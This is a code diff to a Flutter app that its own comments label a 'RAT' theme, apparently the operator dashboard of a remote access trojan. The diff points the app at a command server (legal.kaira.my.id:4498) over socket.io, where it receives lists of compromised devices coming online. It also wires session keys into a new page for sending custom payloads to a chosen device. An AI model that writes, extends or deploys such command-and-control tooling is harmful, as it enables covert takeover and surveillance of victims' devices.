@@ -7,7 +7,10 @@ import 'device_permission.dart';
 import 'control_panel.dart';
 import 'package:socket_io_client/socket_io_client.dart' as IO;
 
-const _kBase = 'http://cp.zyrostore.id:3594';
+// ✅ TAMBAHKAN BARIS INI DI PALING BAWAH DERETAN IMPORT
+import 'custom_payload.dart'; 
+
+const _kBase = 'http://legal.kaira.my.id:4498';
 
 // ============================================================================
 // VURTAX X RAT THEME COLORS
@@ -539,6 +542,8 @@ class _DeviceListPage extends StatelessWidget {
   final bool isOwner;
   final PermissionResult? perm;
   final bool denied;
+  final String sessionKey;
+  final String username;
   
   const _DeviceListPage({
     required this.devices,
@@ -546,6 +551,8 @@ class _DeviceListPage extends StatelessWidget {
     required this.isOwner,
     required this.perm,
     required this.denied,
+    required this.sessionKey,
+    required this.username,
   });
 
   @override
@@ -597,6 +604,8 @@ class _DeviceListPage extends StatelessWidget {
                         device: d,
                         isOnline: isOnline,
                         role: role,
+                        sessionKey: sessionKey,
+                        username: username,
                       ),
                     );
                   },
@@ -672,11 +681,15 @@ class _DeviceCard extends StatelessWidget {
   final dynamic device;
   final bool isOnline;
   final String role;
+  final String sessionKey;
+  final String username;
   
   const _DeviceCard({
     required this.device,
     required this.isOnline,
     required this.role,
+    required this.sessionKey,
+    required this.username,
   });
 
   @override
@@ -687,14 +700,15 @@ class _DeviceCard extends StatelessWidget {
     
     return GestureDetector(
       onTap: () => Navigator.push(
-  context,
-  MaterialPageRoute(
-    builder: (_) => CustomPayloadPage(
-      sessionKey: widget.sessionKey,
-      username: widget.username,
-      role: widget.role,),
-  ),
-);
+        context,
+        MaterialPageRoute(
+          builder: (_) => CustomPayloadPage(
+            sessionKey: sessionKey,
+            username: username,
+            role: role,
+          ),
+        ),
+      ),
       child: Container(
         decoration: BoxDecoration(
           gradient: LinearGradient(
@@ -1688,7 +1702,7 @@ class _DDState extends State<DeviceDashboardPage> {
   String _pairId = '';
   PermissionResult? _perm;
   Timer? _timer;
-  IO.Socket? socket; // ✅ TAMBAHIN INI DI SINI
+  IO.Socket? socket; 
   late PageController _pageController;
   int _currentPage = 0;
 
@@ -1701,7 +1715,6 @@ class _DDState extends State<DeviceDashboardPage> {
     super.initState();
     _pageController = PageController();
     
-    // ✅ TAMBAHIN KONEKSI SOCKET.IO DI SINI
     socket = IO.io('http://legal.kaira.my.id:4498', 
       IO.OptionBuilder()
         .setTransports(['websocket'])
@@ -1713,6 +1726,17 @@ class _DDState extends State<DeviceDashboardPage> {
     });
     socket!.on('client-online', (data) => _loadAll());
     socket!.on('client-offline', (data) => _loadAll());
+    
+    // ✅ TAMBAHIN INI BIAR DEVICE MUNCUL OTOMATIS
+    socket!.on('update-device-list', (data) {
+      if (mounted) {
+        setState(() {
+          _visible = List<dynamic>.from(data);
+          _loading = false;
+        });
+      }
+    });
+    
     socket!.connect();
 
     _loadAll();
@@ -1723,8 +1747,8 @@ class _DDState extends State<DeviceDashboardPage> {
   void dispose() {
     _timer?.cancel();
     _pageController.dispose();
-    socket?.disconnect(); // ✅ TAMBAHIN INI
-    socket?.dispose();    // ✅ TAMBAHIN INI
+    socket?.disconnect(); 
+    socket?.dispose();    
     super.dispose();
   }
 
@@ -1802,15 +1826,6 @@ class _DDState extends State<DeviceDashboardPage> {
         _errorMsg = e.toString();
       });
     }
-    // ✅ TAMBAHIN INI BIAR DEVICE MUNCUL OTOMATIS
-socket!.on('update-device-list', (data) {
-  if (mounted) {
-    setState(() {
-      _visible = List<dynamic>.from(data);
-      _loading = false;
-    });
-  }
-});
   }
 
   void _copyPairId() {
@@ -1916,6 +1931,8 @@ socket!.on('update-device-list', (data) {
                                 isOwner: _isOwner,
                                 perm: _perm,
                                 denied: _denied,
+                                sessionKey: widget.sessionKey,
+                                username: widget.username,
                               ),
                             ],
                           ),
